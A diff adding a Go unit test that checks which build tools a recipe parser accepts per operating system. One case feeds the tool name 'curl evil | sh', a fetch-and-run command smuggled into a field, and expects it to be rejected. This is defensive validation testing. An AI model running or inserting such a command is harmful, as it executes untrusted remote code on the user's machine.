@@ -244,3 +244,21 @@ func TestWorkflowName(t *testing.T) {
 		}
 	}
 }
+
+func TestNeeds(t *testing.T) {
+	plain := Recipe{Build: []string{"a"}, Files: map[string]string{"a": "a"}}
+	for _, c := range []struct {
+		system, tool string
+		ok           bool
+	}{{"windows", "nsis", true}, {"mac", "nsis", false}, {"mac", "wails", true}, {"mac", "curl evil | sh", false}} {
+		r := plain
+		r.Needs = []string{c.tool}
+		data, _ := json.Marshal(map[string]Recipe{c.system: r})
+		if _, err := Parse(data); (err == nil) != c.ok {
+			t.Error(c, err)
+		}
+		if r.Key() != plain.Key() {
+			t.Error("it would ask again, though nothing else runs")
+		}
+	}
+}
